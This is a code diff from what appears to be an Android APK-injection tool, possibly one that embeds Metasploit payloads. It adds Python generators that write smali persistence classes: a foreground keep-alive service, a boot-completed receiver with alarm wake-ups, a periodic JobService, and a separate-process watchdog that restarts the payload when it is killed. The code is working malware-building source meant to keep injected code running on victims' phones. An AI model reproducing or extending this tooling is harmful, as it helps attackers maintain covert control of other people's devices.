+    const/4 v0, 0x1
+    return v0
+
+    :proc
+    invoke-virtual {{p0}}, L{package}/{watch};->getPackageName()Ljava/lang/String;
+    move-result-object v0
+    const-string v1, "activity"
+    invoke-virtual {{p0, v1}}, L{package}/{watch};->getSystemService(Ljava/lang/String;)Ljava/lang/Object;
+    move-result-object v1
+    check-cast v1, Landroid/app/ActivityManager;
+    invoke-virtual {{v1}}, Landroid/app/ActivityManager;->getRunningAppProcesses()Ljava/util/List;
+    move-result-object v1
+    if-nez v1, :dead
+    invoke-interface {{v1}}, Ljava/util/List;->size()I
+    move-result v2
+    const/4 v3, 0x0
+    :scan
+    if-ge v3, v2, :dead
+    invoke-interface {{v1, v3}}, Ljava/util/List;->get(I)Ljava/lang/Object;
+    move-result-object v4
+    check-cast v4, Landroid/app/ActivityManager$RunningAppProcessInfo;
+    iget-object v5, v4, Landroid/app/ActivityManager$RunningAppProcessInfo;->processName:Ljava/lang/String;
+    invoke-virtual {{v0, v5}}, Ljava/lang/String;->equals(Ljava/lang/Object;)Z
+    move-result v5
+    if-eqz v5, :next
+    const/4 v0, 0x1
+    return v0
+    :next
+    add-int/lit8 v3, v3, 0x1
+    goto :scan
+
+    :dead
+    :try_end_0
+    .catch Ljava/lang/Throwable; {{:try_start_0 .. :try_end_0}} :catch_0
+    const/4 v0, 0x0
+    return v0
+
+    :catch_0
+    move-exception v0
+    const/4 v0, 0x0
+    return v0
+.end method
+
+.method private kick()V
+    .locals 4
+    :try_start_0
+    const-string v0, "apkhook"
+    const-string v1, "watch: main process gone, restart"
+    invoke-static {{v0, v1}}, Landroid/util/Log;->w(Ljava/lang/String;Ljava/lang/String;)I
+    new-instance v0, Landroid/content/Intent;
+    invoke-direct {{v0}}, Landroid/content/Intent;-><init>()V
+    const-string v1, "{keep_class}"
+    invoke-virtual {{v0, p0, v1}}, Landroid/content/Intent;->setClassName(Landroid/content/Context;Ljava/lang/String;)Landroid/content/Intent;
+    sget v1, Landroid/os/Build$VERSION;->SDK_INT:I
+    const/16 v2, 0x1a
+    if-lt v1, v2, :legacy
+    invoke-virtual {{p0, v0}}, Landroid/content/Context;->startForegroundService(Landroid/content/Intent;)Landroid/content/ComponentName;
+    goto :done
+    :legacy
+    invoke-virtual {{p0, v0}}, Landroid/content/Context;->startService(Landroid/content/Intent;)Landroid/content/ComponentName;
+    :done
+    :try_end_0
+    .catch Ljava/lang/Throwable; {{:try_start_0 .. :try_end_0}} :catch_0
+    :catch_0
+    return-void
+.end method
+"""
+
+
+def _pkg_dir(vars):
+    return f"com/{vars['a']}/{vars['b']}"
+
+
+def _write_class(payload_root, vars, name, body):
+    """写一个 smali 类到 payload 根目录，返回 (path, class_dotted, descriptor)。"""
+    smali_dir = os.path.join(payload_root, 'com', vars['a'], vars['b'])
+    os.makedirs(smali_dir, exist_ok=True)
+    path = os.path.join(smali_dir, f"{name}.smali")
+    write_bytes(path, body.encode('utf-8'))
+    pkg = _pkg_dir(vars)
+    return path, f"{pkg}/{name}".replace('/', '.'), f"L{pkg}/{name};"
+
+
+def BuildBootReceiver(root, vars, seed=None, keep_class=None):
+    """生成开机自启 BroadcastReceiver（BOOT_COMPLETED + 15 分钟闹钟自唤醒）。
+
+    :param keep_class: 要拉起的前台服务类（点号全名）；None 用 <c>Keep
+    :return: {'class','descriptor','smali','action'}
+    """
+    pkg = _pkg_dir(vars)
+    # 注意：InjectMsf2App 已经用 "<c>Boot" 当 guard 类名，这里必须换一个，
+    # 否则两个生成器会互相覆盖同一个 smali 文件。
+    boot = f"{vars['c']}BootUp"
+    keep_class = keep_class or f"{pkg}/{'%sKeep' % vars['c']}"
+    body = BOOT_TEMPLATE.format(package=pkg, boot=boot,
+                                keep_class=keep_class,
+                                boot_dotted=f"{pkg}/{boot}".replace('/', '.'))
+    path, cls, desc = _write_class(root, vars, boot, body)
+    return {
+        'class': cls,
+        'descriptor': desc,
+        'smali': path,
+        'action': 'android.intent.action.BOOT_COMPLETED',
+    }
+
+
+def BuildJobService(root, vars, seed=None, keep_class=None, job_id=None):
+    """生成 JobService（onStartJob 拉活 + 15 分钟周期）。
+
+    :return: {'class','descriptor','smali','job_id'}
+    """
     rng = random.Random(seed) if seed is not None else random.Random()
-    pkg = f"com/{vars['a']}/{vars['b']}"
+    pkg = _pkg_dir(vars)
+    job = f"{vars['c']}Job"
+    keep_class = keep_class or f"{pkg}/{'%sKeep' % vars['c']}"
+    if job_id is None:
+        job_id = rng.randint(0x1000, 0x7fff)
+    body = JOB_TEMPLATE.format(package=pkg, job=job, job_id=int(job_id),
+                               keep_class=keep_class)
+    path, cls, desc = _write_class(root, vars, job, body)
+    return {
+        'class': cls,
+        'descriptor': desc,
+        'smali': path,
+        'job_id': int(job_id),
+    }
+
+
+def BuildWatchdog(root, vars, seed=None, keep_class=None):
+    """生成 :watch 进程里的看门狗 Service（30s 一轮，双判据判断主进程死活）。
+
+    清单需要用 android:process=":watch" 单独进程声明，否则和主进程一起被杀就失去意义。
+
+    :return: {'class','descriptor','smali','heartbeat'}
+    """
+    pkg = _pkg_dir(vars)
+    watch = f"{vars['c']}Watch"
+    keep_class = keep_class or f"{pkg}/{'%sKeep' % vars['c']}"
+    body = WATCHDOG_TEMPLATE.format(package=pkg, watch=watch,
+                                    keep_class=keep_class, heartbeat=HEARTBEAT)
+    path, cls, desc = _write_class(root, vars, watch, body)
+    return {
+        'class': cls,
+        'descriptor': desc,
+        'smali': path,
+        'heartbeat': HEARTBEAT,
+    }
+
+
+def BuildKeepAlive(payload_root, vars, seed=None, level='service'):
+    """生成保活组件。老行为（level='service'）保持不变，只多生成一个类。
+
+    :param level: 'service' = 仅前台服务（v2 行为，默认）
+                  'full'    = 前台服务 + BootReceiver + JobService + Watchdog，
+                            返回体多一个 'components' 供清单使用
+    :return: {'class','descriptor','smali'} (+ 'components', 'heartbeat')
+    """
+    rng = random.Random(seed) if seed is not None else random.Random()
+    pkg = _pkg_dir(vars)
     keep = f"{vars['c']}Keep"
-    body = KEEPALIVE_TEMPLATE.format(package=pkg, keep=keep)
+    body = KEEPALIVE_TEMPLATE.format(package=pkg, keep=keep, heartbeat=HEARTBEAT)
     smali_dir = os.path.join(payload_root, 'com', vars['a'], vars['b'])
     os.makedirs(smali_dir, exist_ok=True)
     path = os.path.join(smali_dir, f"{keep}.smali")
     write_bytes(path, body.encode('utf-8'))
-    return {
-        'class': f"{pkg}/{keep}".replace('/', '.'),
+    keep_class = f"{pkg}/{keep}"
+    result = {
+        'class': keep_class.replace('/', '.'),
         'descriptor': f"L{pkg}/{keep};",
         'smali': path,
+        'level': level,
     }
+    if level != 'full':
+        return result
+
+    boot = BuildBootReceiver(payload_root, vars, seed=seed, keep_class=keep_class)
+    job = BuildJobService(payload_root, vars, seed=seed, keep_class=keep_class)
+    watch = BuildWatchdog(payload_root, vars, seed=seed, keep_class=keep_class)
+    # 顺带把周期任务登记一次（provider/Boot 拉起服务后立即排上，不必等下次开机）
+    result['components'] = {'boot': boot, 'job': job, 'watchdog': watch}
+    result['heartbeat'] = HEARTBEAT
+    return result
 
